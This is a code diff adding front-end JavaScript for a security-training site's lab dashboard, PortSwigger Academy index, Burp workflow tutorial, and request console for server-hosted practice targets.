+            if (dv && l.d !== dv) continue;
+            if (qs && l.title.toLowerCase().indexOf(qs) < 0 && l.cat.toLowerCase().indexOf(qs) < 0) continue;
+            shown++;
+            if (out.length < 400) {
+              out.push('<a class="acad-row" href="https://portswigger.net' + l.href + '" target="_blank" rel="noopener noreferrer">' +
+                '<span class="acad-t">' + esc(l.title) + '</span>' +
+                '<span class="acad-meta"><span class="chip ' + diffName(l.d) + '">' + diffName(l.d) + '</span>' +
+                '<span class="chip">' + esc(l.cat) + '</span></span></a>');
+            }
+          }
+          list.innerHTML = out.join('') || '<div class="out"><span class="m">No lab matches that filter.</span></div>';
+          cnt.textContent = shown + (shown === 1 ? ' lab' : ' labs');
+        }
+        q.addEventListener('input', paint); cs.addEventListener('change', paint); ds.addEventListener('change', paint);
+        paint();
+        if (window.innerWidth <= 900) setTimeout(function () { window.scrollTo({ top: document.getElementById('main').offsetTop - 60, behavior: 'smooth' }); }, 30);
+      }
+
+      /* ───────────────────────── dashboard ───────────────────────── */
+      function renderDashboard() {
+        currentId = null;
+        if (window.__labActiveCleanup) { try { window.__labActiveCleanup(); } catch (e) {} window.__labActiveCleanup = null; }
+        var main = document.getElementById('main');
+        var nextId = null, totalPts = 0;
+        for (var ni = 0; ni < LABS.length; ni++) {
+          totalPts += LABS[ni].points;
+          if (nextId === null && !done[LABS[ni].id]) nextId = LABS[ni].id;
+        }
+        var nextL = nextId ? LAB_FIND(nextId) : null;
+        var html = '<div class="card" style="margin-bottom:14px"><div style="display:flex;justify-content:space-between;align-items:center;gap:12px;flex-wrap:wrap">' +
+          '<div><div style="font-weight:800;font-size:14px">' + (nextL ? 'Pick up where you left off' : 'Every lab solved 🎉') + '</div>' +
+          '<div style="color:var(--muted);font-size:12px;margin-top:3px">' + doneCount() + ' of ' + LABS.length + ' solved · ' +
+          totalPoints() + ' / ' + totalPts + ' points · ' + ACADEMY_TOTAL + ' real labs in the Academy library</div></div>' +
+          (nextL
+            ? '<button class="btn" id="dash-continue" type="button" style="padding:9px 14px;font-size:12px">▶ Continue: ' + esc(nextL.title) + '</button>'
+            : '<span class="pts-badge">100%</span>') +
+          '</div></div>' +
+          '<div class="tutcard"><h3>🧰 Burp Suite track</h3>' +
+          '<div class="lead">Four labs that follow the real Burp workflow — intercept, Repeater, Intruder, Decoder. The payload lists and request templates below are the exact ones our <b>burp_toolkit.py</b> emits for the Burp agent.</div>' +
+          '<div class="tutsteps">' +
+            '<div class="tutstep"><b>1 · Proxy</b><p>Scope the target, Intercept on, capture the request and <b>Send to Repeater</b>.</p></div>' +
+            '<div class="tutstep"><b>2 · Repeater</b><p>Edit the raw request by hand and resend. This is where a trusted client value becomes a bug.</p></div>' +
+            '<div class="tutstep"><b>3 · Intruder</b><p>Drop a payload set into a marked position and run the attack — status and length show which payload won.</p></div>' +
+            '<div class="tutstep"><b>4 · Decoder</b><p>Walk encodings up and down until the filter no longer recognises the payload.</p></div>' +
+          '</div>' +
+          '<div class="reqpre"><span class="h">Repeater template — burp_toolkit.py --request post-json</span>\nPOST /api/v1/thing HTTP/1.1\nHost: example.com\nUser-Agent: haksterAI\nContent-Type: application/json\n\n{"username":"admin","id":1}</div>' +
+          '</div>' +
+          '<div class="tutcard" style="border-color:#134e2e"><h3>🎓 Academy library — ' + ACADEMY_TOTAL + ' real labs</h3>' +
+          '<div class="lead">The full public PortSwigger Web Security Academy catalogue, scraped and indexed: filter by category or level, then open the real lab. Practise there; capture flags here.</div>' +
+          '<button class="btn ghost" id="dash-academy" type="button" style="padding:8px 12px;font-size:12px;margin-top:10px">Browse the library →</button>' +
+          '</div>' +
+          '<div class="dash-grid">';
+        for (var i = 0; i < LABS.length; i++) {
+          var L = LABS[i];
+          html += '<button class="dcard" data-id="' + L.id + '" type="button" style="text-align:left;font-family:inherit;color:inherit">' +
+            '<div class="top"><h3>' + esc(L.title) + '</h3>' + (done[L.id] ? '<span class="donebadge">✓</span>' : '') + '</div>' +
+            '<div class="chips"><span class="chip ' + L.diff + '">' + L.diff + '</span><span class="chip">' + esc(L.tag) + '</span></div>' +
+            '<div class="sum">' + esc(L.summary) + '</div>' +
+            '<div class="foot"><span style="color:var(--muted)">' + L.points + ' pts</span><span style="color:var(--purple);font-weight:800">Open →</span></div>' +
+            '</button>';
+        }
+        html += '</div>';
+        html += '<div id="pro-wrap"></div>';
+        main.innerHTML = html;
+        main.querySelectorAll('.dcard').forEach(function (b) {
+          b.addEventListener('click', function () { openLab(b.getAttribute('data-id')); });
+        });
+        var da = main.querySelector('#dash-academy');
+        if (da) da.addEventListener('click', renderAcademy);
+        var dc = main.querySelector('#dash-continue');
+        if (dc) dc.addEventListener('click', function () { openLab(nextId); });
+        paintProWrap();
+      }
+
+      /* ───────────────────────── lab view ───────────────────────── */
+      function openLab(id) {
+        var L = LAB_FIND(id);
+        if (!L) return;
+        if (window.__labActiveCleanup) { try { window.__labActiveCleanup(); } catch (e) {} window.__labActiveCleanup = null; }
+        currentId = id;
+        var main = document.getElementById('main');
+        var hints = '';
+        for (var i = 0; i < L.hints.length; i++) hints += '<li>' + L.hints[i] + '</li>';
+
+        var T = TEACH[id] || null;
+        var EX = EXAMPLES[id] || [];
+        var teachHtml = '';
+        if (T) {
+          teachHtml = '<div class="teach">' +
+            '<h4>📚 How this bug works</h4>' +
+            '<div class="tgrid">' +
+              '<div class="tcell"><div class="lbl">' + esc(T.cwe) + '</div><p>' + esc(T.concept) + '</p></div>' +
+              '<div class="tcell"><div class="lbl">Real-world impact</div><p>' + esc(T.impact) + '</p></div>' +
+            '</div>' +
+            '<details class="spoiler"><summary>🛡 How to fix it — the secure pattern</summary>' +
+            '<div class="fixpre">' + esc(T.fix) + '</div></details>' +
+            '<div class="note">Self-contained simulation — nothing leaves your browser. The Academy library below links to the matching real PortSwigger lab.</div>' +
+            '</div>';
+        }
+        var exHtml = '';
+        if (EX.length) {
+          var exBtns = '';
+          for (var xi = 0; xi < EX.length; xi++) {
+            exBtns += '<button class="pay" type="button" data-ex="' + xi + '" title="Load this into the lab input">' +
+              esc(EX[xi].l || EX[xi].v) + '</button>';
+          }
+          exHtml = '<div class="paystrip"><div class="ph">⚡ Real payloads</div>' + exBtns +
+            '<span class="note">Clicking fills the lab’s own field — you still press the lab’s button. Seeing the input change is the lesson.</span></div>';
+        }
+
+        main.innerHTML =
+          '<div class="card">' +
+          '<div class="backbar"><button id="lab-back" type="button">← All labs</button>' +
+          '<span class="pts-badge">' + L.points + ' pts</span></div>' +
+          '<div class="lab-head"><div><h2>' + esc(L.title) + '</h2>' +
+          '<div class="chips"><span class="chip ' + L.diff + '">' + L.diff + '</span><span class="chip">' + esc(L.tag) + '</span>' +
+          (done[L.id] ? '<span class="chip" style="color:var(--green);border-color:#134e2e">✓ solved</span>' : '') + '</div></div></div>' +
+          '<p class="lab-summary">' + esc(L.summary) + '</p>' +
+          '<div class="scenario">🧪 ' + L.scenario + '</div>' +
+          (L.tut ? '<div class="tutbox"><h4>Burp workflow</h4><ol><li>' + L.tut.join('</li><li>') + '</li></ol></div>' : '') +
+          '<div id="lab-body"></div>' +
+          exHtml +
+          teachHtml +
+          '<div class="hints"><button id="hint-toggle" type="button">💡 Show hints</button><ol id="hint-list">' + hints + '</ol></div>' +
+          '<div class="flagwin" id="lab-flag"><div class="t">🚩 Flag captured</div><div class="f" id="lab-flag-txt"></div>' +
+          '<div class="d">That is the objective of this lab. Read the debrief, then take the next target.</div>' +
+          '<div class="fixmini" id="lab-debrief"></div>' +
+          '<div class="nextrow"><button class="btn" id="lab-next" type="button">Next lab →</button>' +
+          '<button class="btn ghost" id="lab-all" type="button">All labs</button></div></div>' +
+          '</div>';
+
+        main.querySelector('#lab-back').addEventListener('click', renderDashboard);
+        var ht = main.querySelector('#hint-toggle'), hl = main.querySelector('#hint-list');
+        ht.addEventListener('click', function () {
+          var on = hl.classList.toggle('show');
+          ht.textContent = on ? '💡 Hide hints' : '💡 Show hints';
+        });
+
+        var body = main.querySelector('#lab-body');
+
+        /* Payload chips fill the lab field only — the learner still fires it. */
+        main.querySelectorAll('.pay').forEach(function (b) {
+          b.addEventListener('click', function () {
+            var ex = EX[Number(b.getAttribute('data-ex'))] || null;
+            if (!ex) return;
+            var t = null;
+            if (ex.s) { try { t = body.querySelector(ex.s); } catch (err) { t = null; } }
+            if (!t) t = body.querySelector('input, textarea');
+            if (!t) return;
+            t.value = ex.v;
+            try { t.dispatchEvent(new Event('input', { bubbles: true })); } catch (err) {}
+            try { t.focus(); t.setSelectionRange(t.value.length, t.value.length); } catch (err) {}
+          });
+        });
+
+        var flagWin = main.querySelector('#lab-flag');
+        var flagTxt = main.querySelector('#lab-flag-txt');
+        var debrief = main.querySelector('#lab-debrief');
+        function paintDebrief() {
+          if (!T || !debrief) return;
+          debrief.innerHTML = '<b>What you just did:</b> ' + esc(T.concept) +
+            '<br><b>Impact:</b> ' + esc(T.impact) +
+            '<br><b>Prevent it:</b> ' + esc(T.fixShort) +
+            '<br><span style="color:#4f7a63">Full secure-code pattern is under “How to fix it” above — and the Academy library has the matching real PortSwigger lab.</span>';
+        }
+        function win() {
+          flagTxt.textContent = L.flag;
+          paintDebrief();
+          flagWin.classList.add('show');
+          if (!done[L.id]) {
+            done[L.id] = { at: Date.now() };
+            saveProgress();
+            paintScore();
+          }
+        }
+        if (done[L.id]) { flagTxt.textContent = L.flag; paintDebrief(); flagWin.classList.add('show'); }
+
+        function nextLabId() {
+          var i0 = 0;
+          for (var a = 0; a < LABS.length; a++) if (LABS[a].id === id) { i0 = a; break; }
+          for (var k = 1; k <= LABS.length; k++) {
+            var cand = LABS[(i0 + k) % LABS.length];
+            if (!done[cand.id]) return cand.id;
+          }
+          return null;
+        }
+        var nid = nextLabId();
+        var nextBtn = main.querySelector('#lab-next');
+        if (nid) {
+          nextBtn.textContent = 'Next lab →';
+          nextBtn.addEventListener('click', function () { openLab(nid); });
+        } else {
+          nextBtn.textContent = 'All done ↺';
+          nextBtn.addEventListener('click', renderDashboard);
+        }
+        main.querySelector('#lab-all').addEventListener('click', renderDashboard);
+        try { L.mount(body, win); } catch (e) {
+          body.innerHTML = '<div class="out"><span class="r">Lab failed to load: ' + esc(e.message) + '</span></div>';
+        }
+        window.__labActiveCleanup = (L.cleanup ? function () { L.cleanup(); } : null);
+
+        // On phones the sidebar scrolls; make sure the lab content is in view.
+        if (window.innerWidth <= 900) {
+          setTimeout(function () { window.scrollTo({ top: document.getElementById('main').offsetTop - 60, behavior: 'smooth' }); }, 30);
+        }
+        // Reflect active state.
+        document.querySelectorAll('.labitem').forEach(function (b) {
+          b.classList.toggle('active', b.getAttribute('data-id') === id);
+        });
+      }
+
+      /* ═══════════════════ Hakster Labs Pro — real, server-verified targets ═══════════════════ */
+      /* Ten genuine vulnerability classes, each running as a live endpoint on our own API
+         server (server/src/labs.js). Nothing is simulated in the browser: the request really
+         leaves, the server really makes the mistake, and only the server releases that
+         account's flag once it has recorded the solve. The free browser labs above are
+         unchanged. Pro is gated by the same paid-plan line the CLI uses — no new price. */
+      var PRO = {
+        labs: [], tier: '', pro: false, plan: '', solved: {},
+        loaded: false, failed: false, why: '', totals: { proPoints: 0 }
+      };
+
+      function pApi() { return window.location.port === '4321' ? 'http://localhost:3579' : ''; }
+
+      function pToken() {
+        try {
+          return localStorage.getItem('hakster_google_token') || localStorage.getItem('hakster_api_key') || '';
+        } catch (e) { return ''; }
+      }
+
+      function pHeaders(json) {
+        var h = { 'x-api-key': pToken() };
+        if (json) h['content-type'] = 'application/json';
+        return h;
+      }
+
+      function pReq(method, path, body, cb, extra) {
+        var h = pHeaders(!!body);
+        if (extra) {
+          for (var k in extra) {
+            if (Object.prototype.hasOwnProperty.call(extra, k)) h[k] = String(extra[k]);
+          }
+        }
+        var opts = { method: method, headers: h };
+        if (body) opts.body = typeof body === 'string' ? body : JSON.stringify(body);
+        fetch(pApi() + path, opts).then(function (r) {
+          return r.text().then(function (t) {
+            var j = null;
+            try { j = JSON.parse(t); } catch (e) { j = null; }
+            cb(null, r.status, j, t);
+          });
+        }).catch(function (e) { cb(e || new Error('network')); });
+      }
+
+      function proFind(id) {
+        for (var i = 0; i < PRO.labs.length; i++) if (PRO.labs[i].id === id) return PRO.labs[i];
+        return null;
+      }
+
+      function proMarkSolved(id, pts, repaintDash) {
+        if (!done[id]) { done[id] = { at: Date.now(), pro: true, points: pts || 0 }; saveProgress(); }
+        PRO.solved[id] = true;
+        paintScore();
+        paintSidePro();
+        if (repaintDash && document.getElementById('pro-wrap')) paintProWrap();
+      }
+
+      /* ── catalogue ── */
+      function loadCatalog(cb) {
+        pReq('GET', '/api/labs/catalog', null, function (err, status, data) {
+          if (err || !data || !data.ok) {
+            PRO.loaded = true;
+            PRO.failed = true;
+            PRO.why = err ? 'network' : (status === 404 ? 'pending' : (status === 401 ? 'signed-out' : 'unavailable'));
+            paintSidePro();
+            if (document.getElementById('pro-wrap')) paintProWrap();
+            if (cb) cb();
+            return;
+          }
+          PRO.labs = data.proLabs || [];
+          PRO.tier = data.tier || '';
+          PRO.pro = !!data.pro;
+          PRO.plan = data.plan || '';
+          PRO.totals = data.totals || { proPoints: 0 };
+          PRO.loaded = true;
+          PRO.failed = false;
+          PRO.why = '';
+          var sv = data.solved || [];
+          for (var i = 0; i < sv.length; i++) {
+            PRO.solved[sv[i].id] = true;
+            if (!done[sv[i].id] && proFind(sv[i].id)) {
+              done[sv[i].id] = { at: Date.parse(sv[i].at) || Date.now(), pro: true };
+            }
+          }
+          saveProgress();
+          paintScore();
+          paintSidePro();
+          if (document.getElementById('pro-wrap')) paintProWrap();
+          if (cb) cb();
+        });
+      }
+
+      /* Called by the auth gate once it knows who is signed in. */
+      window.__labApplyTier = function () { loadCatalog(); };
+
+      /* ── sidebar ── */
+      function paintSidePro() {
+        var host = document.getElementById('side-pro');
+        if (!host) return;
+        var html = '<div class="grp">Pro targets · server-verified</div>';
+        if (!PRO.loaded && !PRO.failed) {
+          html += '<div style="padding:6px 10px;font-size:11px;color:var(--muted)">Loading…</div>';
+        } else if (PRO.failed) {
+          html += '<div style="padding:6px 10px;font-size:11px;color:var(--muted);line-height:1.5">' +
+            (PRO.why === 'signed-out'
+              ? 'Sign in to see the Pro targets.'
+              : 'The Pro targets are staged on the server and appear after its next restart.') + '</div>';
+        } else {
+          for (var i = 0; i < PRO.labs.length; i++) {
+            var L = PRO.labs[i];
+            html += '<button class="labitem pro' + (L.locked ? ' locked' : '') + '" data-id="' + esc(L.id) + '" data-pro="1" type="button">' +
+              '<span class="dot">' + (PRO.solved[L.id] ? '✓' : '') + '</span>' +
+              '<span class="nm">' + esc(L.title) + '</span>' +
+              '<span class="df ' + esc(L.diff) + '">' + esc(L.diff) + '</span></button>';
+          }
+        }
+        host.innerHTML = html;
+        var btns = host.querySelectorAll('[data-pro]');
+        for (var b = 0; b < btns.length; b++) {
+          (function (el) {
+            el.addEventListener('click', function () { openProLab(el.getAttribute('data-id')); });
+          })(btns[b]);
+        }
+      }
+
+      /* ── dashboard band + cards ── */
+      function paintProWrap() {
+        var host = document.getElementById('pro-wrap');
+        if (!host) return;
+        if (!PRO.loaded && !PRO.failed) { host.innerHTML = ''; return; }
+        if (PRO.failed) {
+          host.innerHTML = '<div class="proband"><div><div class="pt">⚡ Pro targets — server-verified</div>' +
+            '<div class="ps">' + (PRO.why === 'signed-out'
+              ? 'Sign in to load the ten live targets.'
+              : 'These ten live targets are staged on the API server and fill in once it has restarted onto the new routes.') +
+            '</div></div><span class="tierpill free">' + (PRO.why === 'signed-out' ? 'signed out' : 'staged') + '</span></div>';
+          return;
+        }
+        var solvedN = 0, pts = 0;
+        for (var i = 0; i < PRO.labs.length; i++) {
+          if (PRO.solved[PRO.labs[i].id]) { solvedN++; pts += PRO.labs[i].points; }
+        }
+        var totalPts = PRO.totals.proPoints || 0;
+        var pill = PRO.pro
+          ? '<span class="tierpill">' + esc(PRO.tier === 'owner' ? 'owner · unlocked' : (PRO.plan || 'pro') + ' · unlocked') + '</span>'
+          : '<a class="btn" href="/plans" style="text-decoration:none;padding:7px 12px;font-size:11.5px">Unlock Pro →</a>';
+        var html = '<div class="proband"><div><div class="pt">⚡ Pro targets — the real things</div>' +
+          '<div class="ps">Ten vulnerability classes running as live endpoints on our own API. The request leaves your browser, the server makes the mistake, and the server releases the flag. ' +
+          solvedN + '/' + PRO.labs.length + ' solved · ' + pts + '/' + totalPts + ' pts</div></div>' + pill + '</div>';
+        html += '<div class="dash-grid">';
+        for (var j = 0; j < PRO.labs.length; j++) {
+          var L = PRO.labs[j];
+          html += '<button class="dcard" data-pro-id="' + esc(L.id) + '" type="button" style="text-align:left;font-family:inherit;color:inherit">' +
+            '<div class="top"><h3>' + esc(L.title) + '</h3>' + (PRO.solved[L.id] ? '<span class="donebadge">✓</span>' : '') + '</div>' +
+            '<div class="chips"><span class="chip ' + esc(L.diff) + '">' + esc(L.diff) + '</span>' +
+            '<span class="chip">' + esc(L.tag) + '</span>' +
+            (L.locked ? '<span class="chip" style="color:var(--amber);border-color:#4a3a10">🔒 pro</span>' : '') + '</div>' +
+            '<div class="sum">' + esc(L.summary) + '</div>' +
+            '<div class="foot"><span style="color:var(--muted)">' + L.points + ' pts · ' + esc(L.cwe) + '</span>' +
+            '<span style="color:var(--purple);font-weight:800">' + (L.locked ? 'Locked →' : 'Open →') + '</span></div>' +
+            '</button>';
+        }
+        html += '</div>';
+        host.innerHTML = html;
+        var cards = host.querySelectorAll('[data-pro-id]');
+        for (var c = 0; c < cards.length; c++) {
+          (function (el) {
+            el.addEventListener('click', function () { openProLab(el.getAttribute('data-pro-id')); });
+          })(cards[c]);
+        }
+      }
+
+      /* ── locked view ── */
+      function renderProLock(lab) {
+        currentId = null;
+        var main = document.getElementById('main');
+        main.innerHTML = '<div class="card">' +
+          '<div class="backbar"><button id="pro-back" type="button">← All labs</button>' +
+            '<span class="pts-badge">' + lab.points + ' pts</span></div>' +
+          '<div class="lab-head"><div><h2>' + esc(lab.title) + '</h2>' +
+            '<div class="chips"><span class="chip ' + esc(lab.diff) + '">' + esc(lab.diff) + '</span>' +
+            '<span class="chip">' + esc(lab.tag) + '</span>' +
+            '<span class="chip" style="color:var(--green);border-color:#134e2e">' + esc(lab.cwe) + '</span></div></div></div>' +
+          '<p class="lab-summary">' + esc(lab.summary) + '</p>' +
+          '<div class="lockcard"><div class="lk">🔒</div>' +
+            '<h3>This target is part of Hakster Labs Pro</h3>' +
+            '<p>Ten live, server-verified targets. A real request goes out, a live endpoint makes the mistake, and the flag is released only when the server records your solve. Every target carries its own lesson tab and its own tutor.</p>' +
+            '<p style="margin-top:8px;color:#a78bfa">Included with any paid plan — the same entitlement the CLI uses.</p>' +
+            '<a class="btn" href="/plans" style="margin-top:14px;text-decoration:none;display:inline-block;padding:9px 16px">See plans →</a>' +
+            '<div style="margin-top:12px"><button id="pro-back2" type="button" style="background:none;border:0;color:var(--muted);font-family:inherit;font-size:11.5px;cursor:pointer">← back to labs</button></div>' +
+          '</div></div>';
+        var b1 = main.querySelector('#pro-back'); if (b1) b1.addEventListener('click', renderDashboard);
+        var b2 = main.querySelector('#pro-back2'); if (b2) b2.addEventListener('click', renderDashboard);
+      }
+
+      /* ── the lab view: Target · Lesson · Tutor ── */
+      function openProLab(id) {
+        if (!PRO.loaded) {
+          if (PRO.failed) { loadCatalog(function () { openProLab(id); }); }
+          return;
+        }
+        var lab = proFind(id);
+        if (!lab) return;
+        if (lab.locked) return renderProLock(lab);
+        if (window.__labActiveCleanup) { try { window.__labActiveCleanup(); } catch (e) {} window.__labActiveCleanup = null; }
+        currentId = lab.id;
+
+        var main = document.getElementById('main');
+        var docs = lab.docs || [];
+        var methods = [];
+        for (var i = 0; i < docs.length; i++) {
+          if (methods.indexOf(docs[i].method) < 0) methods.push(docs[i].method);
+        }
+        if (!methods.length) methods.push('GET');
+        var docOpts = '';
+        for (var m = 0; m < methods.length; m++) {
+          docOpts += '<option value="' + esc(methods[m]) + '">' + esc(methods[m]) + '</option>';
+        }
+        var starters = '';
+        for (var s = 0; s < docs.length; s++) {
+          var lbl = docs[s].path.replace('/api/labs/pro/', '');
+          starters += '<button class="starter" type="button" data-doc="' + s + '"><b>' + esc(docs[s].method) + '</b> ' + esc(lbl) + '</button>';
+        }
+        var hintsHtml = '';
+        for (var h = 0; h < (lab.hints || []).length; h++) hintsHtml += '<li>' + lab.hints[h] + '</li>';
+        var LS = lab.lesson || {};
+
+        main.innerHTML = '<div class="card">' +
+          '<div class="backbar"><button id="pro-back" type="button">← All labs</button>' +
+            '<span class="pts-badge">' + lab.points + ' pts</span></div>' +
+          '<div class="lab-head"><div><h2>' + esc(lab.title) + '</h2>' +
+            '<div class="chips"><span class="chip ' + esc(lab.diff) + '">' + esc(lab.diff) + '</span>' +
+            '<span class="chip">' + esc(lab.tag) + '</span>' +
+            '<span class="chip" style="color:var(--green);border-color:#134e2e">' + esc(lab.cwe) + '</span>' +
+            '<span class="chip" style="color:var(--purple);border-color:#2c2550">live endpoint</span>' +
+            (PRO.solved[lab.id] ? '<span class="chip" style="color:var(--green);border-color:#134e2e">✓ solved</span>' : '') +
+            '</div></div></div>' +
+          '<p class="lab-summary">' + esc(lab.summary) + '</p>' +
+          '<div class="tabbar" id="pro-tabs">' +
+            '<button class="tab on" data-tab="target" type="button">🎯 Target</button>' +
+            '<button class="tab" data-tab="lesson" type="button">📚 Lesson</button>' +
+            '<button class="tab" data-tab="tutor" type="button">💬 Tutor</button>' +
+          '</div>' +
+          '<div class="tabpane on" data-pane="target">' +
+            '<div class="scenario">🧪 ' + (lab.scenario || '') + '</div>' +
+            '<div class="objbox"><b>Objective</b>' + esc(lab.objective || '') + '</div>' +
+            '<div class="console">' +
+              '<div class="chead"><span class="ct">Request console · ' + esc(lab.id) + '</span>' +
+                '<span style="font-size:10.5px;color:var(--muted)">sent to the live endpoint</span></div>' +
+              '<div class="cbody">' +
+                '<div style="margin-bottom:8px">' + starters + '</div>' +
+                '<div class="reqline">' +
+                  '<select class="m" id="pro-method">' + docOpts + '</select>' +
+                  '<input class="p" id="pro-path" spellcheck="false" autocomplete="off" placeholder="/api/labs/pro/…" />' +
+                '</div>' +
+                '<textarea class="b" id="pro-body" spellcheck="false" placeholder="request body (JSON) — leave empty for GET"></textarea>' +
+                '<div class="reqline" style="margin-top:8px">' +
+                  '<input class="p" id="pro-head" spellcheck="false" autocomplete="off" style="flex:1 1 100%" placeholder=\'extra headers (JSON, optional) — e.g. {"authorization":"Bearer …"}\' />' +
+                '</div>' +
+                '<div class="cfoot">' +
+                  '<button class="btn" id="pro-send" type="button">Send request</button>' +
+                  (lab.id === 'pro-race' ? '<button class="btn ghost" id="pro-burst" type="button">Burst ×4 at once</button>' : '') +
+                  '<span class="hint">The server answers with its real state. Nothing is faked in the browser.</span>' +
+                '</div>' +
+                '<div id="pro-resp"></div>' +
+              '</div>' +
+            '</div>' +
+            '<div class="flagbox" id="pro-flagbox"><div class="ft">🚩 Flag</div><div id="pro-flag-inner"></div></div>' +
+          '</div>' +
+          '<div class="tabpane" data-pane="lesson">' +
+            '<div class="teach">' +
+              '<h4>📚 How this bug works</h4>' +
+              '<div class="tgrid">' +
+                '<div class="tcell"><div class="lbl">' + esc(lab.cwe) + '</div><p>' + esc(LS.concept || '') + '</p></div>' +
+                '<div class="tcell"><div class="lbl">Real-world impact</div><p>' + esc(LS.impact || '') + '</p></div>' +
+              '</div>' +
+              '<details class="spoiler"><summary>🛡 How to fix it — the secure pattern</summary>' +
+                '<div class="fixpre">' + esc(LS.fix || '') + '</div></details>' +
+              '<div class="note">' + esc(LS.fixShort || '') + '</div>' +
+            '</div>' +
+            '<div class="hints"><button id="pro-hint-toggle" type="button">💡 Show hints</button>' +
+              '<ol id="pro-hint-list">' + hintsHtml + '</ol></div>' +
+            '<div class="console"><div class="chead"><span class="ct">Lab notebook</span>' +
+              '<span style="font-size:10.5px;color:var(--muted)">private to your account</span></div>' +
+              '<div class="cbody" id="pro-note-body"></div></div>' +
+          '</div>' +
+          '<div class="tabpane" data-pane="tutor">' +
+            '<div class="chatwrap"><div class="chatlog" id="pro-chat-log"></div>' +
+              '<div class="chatin">' +
+                '<textarea id="pro-chat-in" placeholder="Ask the tutor about this target — why the payload worked, how to spot it, how to fix it…"></textarea>' +
+                '<button class="btn" id="pro-chat-send" type="button">Send</button>' +
+                '<div class="meta" id="pro-chat-meta">Answers stream from our own model. Your flag is never sent to it.</div>' +
+              '</div>' +
+            '</div>' +
+          '</div>' +
+        '</div>';
+
+        proWire(lab, main);
+        proFlagArea(lab, main);
+        proNotes(lab, main);
+        proChatOpen(lab, main);
+        proCheckInstance(lab, main, true);
+        try {
+          var card = main.querySelector('.card');
+          if (card && window.innerWidth < 900) window.scrollTo(0, 0);
+          else if (card) card.scrollIntoView({ behavior: 'smooth', block: 'start' });
+        } catch (e) {}
+        var items = document.querySelectorAll('.labitem');
+        for (var q = 0; q < items.length; q++) {
+          items[q].classList.toggle('active', items[q].getAttribute('data-id') === lab.id);
+        }
+      }
+
+      function proWire(lab, main) {
+        var back = main.querySelector('#pro-back');
+        if (back) back.addEventListener('click', renderDashboard);
+
+        var tabs = main.querySelectorAll('#pro-tabs .tab');
+        for (var i = 0; i < tabs.length; i++) {
+          (function (t) {
+            t.addEventListener('click', function () {
+              var name = t.getAttribute('data-tab');
+              for (var k = 0; k < tabs.length; k++) tabs[k].classList.toggle('on', tabs[k] === t);
+              var panes = main.querySelectorAll('.tabpane');
+              for (var p = 0; p < panes.length; p++) {
+                panes[p].classList.toggle('on', panes[p].getAttribute('data-pane') === name);
+              }
+              if (name === 'tutor') {
+                var ci = main.querySelector('#pro-chat-in');
+                if (ci) setTimeout(function () { try { ci.focus(); } catch (e) {} }, 40);
+              }
+            });
+          })(tabs[i]);
+        }
+
+        var starters = main.querySelectorAll('[data-doc]');
+        for (var s = 0; s < starters.length; s++) {
+          (function (el) {
+            el.addEventListener('click', function () {
+              var d = (lab.docs || [])[Number(el.getAttribute('data-doc'))];
+              if (!d) return;
+              var mEl = main.querySelector('#pro-method');
+              var pEl = main.querySelector('#pro-path');
+              var bEl = main.querySelector('#pro-body');
+              if (mEl) mEl.value = d.method;
+              if (pEl) pEl.value = d.path;
+              if (bEl) bEl.value = d.body || '';
+              if (pEl) { try { pEl.focus(); } catch (e) {} }
+            });
+          })(starters[s]);
+        }
+
+        var first = (lab.docs || [])[0];
+        if (first) {
+          var fm = main.querySelector('#pro-method'); if (fm) fm.value = first.method;
+          var fp = main.querySelector('#pro-path'); if (fp) fp.value = first.path;
+          var fb = main.querySelector('#pro-body'); if (fb) fb.value = first.body || '';
+        }
+
+        var send = main.querySelector('#pro-send');
+        if (send) send.addEventListener('click', function () { proFire(lab, main, false); });
+        var burst = main.querySelector('#pro-burst');
+        if (burst) burst.addEventListener('click', function () { proFire(lab, main, true); });
+
+        var ht = main.querySelector('#pro-hint-toggle');
+        if (ht) {
+          ht.addEventListener('click', function () {
+            var hl = main.querySelector('#pro-hint-list');
+            var on = hl.classList.toggle('show');
+            ht.textContent = on ? '🙈 Hide hints' : '💡 Show hints';
+          });
+        }
+      }
+
+      function proFire(lab, main, burst) {
+        var mEl = main.querySelector('#pro-method');
+        var pEl = main.querySelector('#pro-path');
+        var bEl = main.querySelector('#pro-body');
+        var hEl = main.querySelector('#pro-head');
+        var out = main.querySelector('#pro-resp');
+        if (!out) return;
+        var path = String(pEl ? pEl.value : '').trim();
+        if (!path) path = ((lab.docs || [])[0] || {}).path || '';
+        if (path.charAt(0) !== '/') path = '/' + path;
+        if (pEl) pEl.value = path;
+        var method = String(mEl ? mEl.value : 'GET').toUpperCase();
+        var body = String(bEl ? bEl.value : '').trim();
+        if (method === 'GET' || method === 'HEAD') body = '';
+        var extra = null;
+        var rawH = String(hEl ? hEl.value : '').trim();
+        if (rawH) {
+          try { extra = JSON.parse(rawH); } catch (e) { extra = null; }
+          if (!extra || typeof extra !== 'object') {
+            out.innerHTML = '<div class="resp"><div class="rhead"><span class="code err">headers</span>' +
+              '<span>Extra headers must be a JSON object.</span></div></div>';
+            return;
+          }
+        }
+        if (burst) return proBurst(lab, main, method, path, body, extra);
+        out.innerHTML = '<div class="resp"><div class="rhead"><span class="code warn">…</span>' +
+          '<span>' + esc(method) + ' ' + esc(path) + '</span></div>' +
+          '<pre>sending…</pre></div>';
+        pReq(method, path, body || null, function (err, status, data, text) {
+          proRenderResp(out, err, status, data, text);
+          proCheckInstance(lab, main, false);
+        }, extra);
+      }
+
+      function proBurst(lab, main, method, path, body, extra) {
+        var out = main.querySelector('#pro-resp');
+        var n = 4, left = n, rows = [];
+        out.innerHTML = '<div class="resp"><div class="rhead"><span class="code warn">burst</span>' +
+          '<span>' + n + ' requests in flight at once</span></div><pre id="pro-burst-pre">…</pre></div>';
+        for (var i = 0; i < n; i++) {
+          (function (k) {
+            pReq(method, path, body || null, function (err, status, data, text) {
+              rows[k] = err ? ('network error: ' + (err.message || '')) : (status + '  ' + String(text || '').replace(/\s+/g, ' ').slice(0, 170));
+              left--;
+              if (left === 0) {
+                var pre = out.querySelector('#pro-burst-pre');
+                if (pre) {
+                  var s = '';
+                  for (var j = 0; j < rows.length; j++) s += '#' + (j + 1) + '  ' + rows[j] + '\n';
+                  pre.textContent = s;
+                }
+                proCheckInstance(lab, main, false);
+              }
+            }, extra);
+          })(i);
+        }
+      }
+
+      function proRenderResp(out, err, status, data, text) {
+        if (err) {
+          out.innerHTML = '<div class="resp"><div class="rhead"><span class="code err">network</span>' +
+            '<span>' + esc(err.message || 'request failed') + '</span></div>' +
+            '<pre>The browser could not reach the API server. On the live site this always works; on a local preview it needs the server on :3579.</pre></div>';
+          return;
+        }
